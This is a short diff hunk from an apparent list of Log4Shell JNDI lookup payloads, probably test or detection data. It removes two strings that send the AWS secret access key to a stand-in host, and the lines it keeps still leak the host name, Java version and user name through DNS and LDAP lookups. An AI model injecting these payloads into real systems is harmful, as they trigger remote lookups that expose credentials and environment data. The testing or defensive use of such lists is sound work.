@@ -68,8 +68,6 @@ ${jndi:dns://${hostName}.fake.domain}
 ${jndi:dns:/${hostName}.fake.domain}
 ${jndi:dns://fake.domain/asds}
 ${jndi:dns:/fake.domain/asds}
-${jndi:ldap://${env:AWS_SECRET_ACCESS_KEY}.fake.domain} 
-${jndi:ldap:/${env:AWS_SECRET_ACCESS_KEY}.fake.domain} 
 ${jndi:ldap://${env:JAVA_VERSION}.fake.domain/a}
 ${jndi:ldap:/${env:JAVA_VERSION}.fake.domain/a}
 ${jndi:ldap://${env:USER}.fake.domain/}
